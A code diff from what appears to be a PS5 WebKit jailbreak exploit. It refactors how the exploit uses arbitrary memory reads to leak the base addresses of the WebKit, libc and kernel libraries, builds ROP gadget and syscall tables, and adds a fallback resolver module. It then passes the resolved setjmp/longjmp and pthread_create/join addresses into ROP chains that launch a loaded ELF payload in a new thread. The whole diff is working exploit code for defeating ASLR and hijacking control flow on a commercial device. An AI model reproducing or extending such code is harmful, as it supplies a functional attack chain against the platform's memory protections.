@@ -463,8 +463,17 @@ async function prepare(p) {
   let textAreaVtPtr = p.read8(p.leakval(textArea).add32(0x18));
 
   let textAreaVtable = p.read8(textAreaVtPtr);
-  let libSceNKWebKitBase = null;
   const ctor = globalThis.__ps5NativeCtor;
+  let libSceNKWebKitBase;
+  let libSceLibcInternalBase;
+  let libKernelBase;
+  let gadgets;
+  let syscalls;
+  let setjmp;
+  let longjmp;
+  let pthreadCreate;
+  let pthreadJoin;
+
   if (
     typeof OFFSET_wk_host_constructor_candidates !== "undefined" &&
     OFFSET_wk_host_constructor_candidates.length &&
@@ -485,24 +494,50 @@ async function prepare(p) {
       }
     }
   }
-  if (libSceNKWebKitBase === null)
-    throw new Error(
-      "no host-constructor candidate gave a valid base (ctor=0x" +
-        ctor.toString(16) +
-        ")",
+
+  if (libSceNKWebKitBase !== null && libSceNKWebKitBase !== undefined) {
+    libSceLibcInternalBase = p.read8(
+      libSceNKWebKitBase.add32(OFFSET_wk_memset_import),
     );
+    libSceLibcInternalBase.sub32inplace(OFFSET_lc_memset);
+    libKernelBase = p.read8(
+      libSceNKWebKitBase.add32(OFFSET_wk___stack_chk_guard_import),
+    );
+    libKernelBase.sub32inplace(OFFSET_lk___stack_chk_guard);
+    gadgets = {};
+    for (let gadget in wk_gadgetmap)
+      gadgets[gadget] = libSceNKWebKitBase.add32(wk_gadgetmap[gadget]);
+    syscalls = {};
+    for (let sysc in syscall_map)
+      syscalls[sysc] = libKernelBase.add32(syscall_map[sysc]);
+    setjmp = libSceLibcInternalBase.add32(OFFSET_lc_setjmp);
+    longjmp = libSceLibcInternalBase.add32(OFFSET_lc_longjmp);
+    pthreadCreate = libKernelBase.add32(OFFSET_lk_pthread_create_name_np);
+    pthreadJoin = libKernelBase.add32(OFFSET_lk_pthread_join);
+  } else {
+    const ctorAddress = new int64(ctor >>> 0, Math.floor(ctor / 0x100000000));
+    const resolver = await import("./webkit-compat.js?v=1");
+    const compatibility = await resolver.resolveWebKitCompatibility(
+      p,
+      ctorAddress,
+    );
+    libSceNKWebKitBase = compatibility.webkitBase;
+    libSceLibcInternalBase = compatibility.libcBase;
+    libKernelBase = compatibility.kernelBase;
+    gadgets = compatibility.gadgets;
+    syscalls = compatibility.syscalls;
+    setjmp = compatibility.setjmp;
+    longjmp = compatibility.longjmp;
+    pthreadCreate = compatibility.pthreadCreate;
+    pthreadJoin = compatibility.pthreadJoin;
+    jbmark(
+      "WEBKIT-BASE-ELF",
+      "base=0x" + libSceNKWebKitBase.toString(),
+    );
+  }
 
-  let libSceLibcInternalBase = p.read8(
-    libSceNKWebKitBase.add32(OFFSET_wk_memset_import),
-  );
   __rep("PREP-LIBS", "wk=0x" + libSceNKWebKitBase.toString());
-  libSceLibcInternalBase.sub32inplace(OFFSET_lc_memset);
-
-  let libKernelBase = p.read8(
-    libSceNKWebKitBase.add32(OFFSET_wk___stack_chk_guard_import),
-  );
   __rep("PREP-LIBS-KERNEL", "lk=0x" + libKernelBase.toString());
-  libKernelBase.sub32inplace(OFFSET_lk___stack_chk_guard);
 
   // once per run, before any racer exists
   jbmark(
@@ -514,16 +549,6 @@ async function prepare(p) {
       "-lc=0x" +
       libSceLibcInternalBase.toString(),
   );
-
-  let gadgets = {};
-  let syscalls = {};
-
-  for (let gadget in wk_gadgetmap) {
-    gadgets[gadget] = libSceNKWebKitBase.add32(wk_gadgetmap[gadget]);
-  }
-  for (let sysc in syscall_map) {
-    syscalls[sysc] = libKernelBase.add32(syscall_map[sysc]);
-  }
 
   let nogc = [];
 
@@ -660,7 +685,7 @@ async function prepare(p) {
   function pre_chain(chain) {
     chain.push(gadgets["pop rdi"]);
     chain.push(original_context);
-    chain.push(libSceLibcInternalBase.add32(OFFSET_lc_setjmp));
+    chain.push(setjmp);
   }
 
   async function launch_chain(chain) {
@@ -670,7 +695,7 @@ async function prepare(p) {
     chain.push_write8(stack_pointer_ptr, original_value_of_stack_pointer_ptr);
     chain.push(gadgets["pop rdi"]);
     chain.push(original_context);
-    chain.push(libSceLibcInternalBase.add32(OFFSET_lc_longjmp));
+    chain.push(longjmp);
 
     if (window.jb && window.jb.hot)
       jbmark(
@@ -753,6 +778,8 @@ async function prepare(p) {
     libSceNKWebKitBase: libSceNKWebKitBase,
     libSceLibcInternalBase: libSceLibcInternalBase,
     libKernelBase: libKernelBase,
+    pthreadCreate: pthreadCreate,
+    pthreadJoin: pthreadJoin,
     nogc: nogc,
     syscalls: syscalls,
     gadgets: gadgets,
@@ -1399,7 +1426,7 @@ async function main(userlandRW, wkOnly = false) {
 
         await log("    Executing...", LogLevel.INFO);
         await chain.call(
-          p.libKernelBase.add32(OFFSET_lk_pthread_create_name_np),
+          p.pthreadCreate,
           pthread_handle_store,
           0x0,
           mapping_addr.add32(elf_entry_point),
@@ -1410,7 +1437,7 @@ async function main(userlandRW, wkOnly = false) {
 
       var wait_for_elf_to_exit = async function () {
         await chain.call(
-          p.libKernelBase.add32(OFFSET_lk_pthread_join),
+          p.pthreadJoin,
           p.read8(pthread_handle_store),
           pthread_value_store,
         );
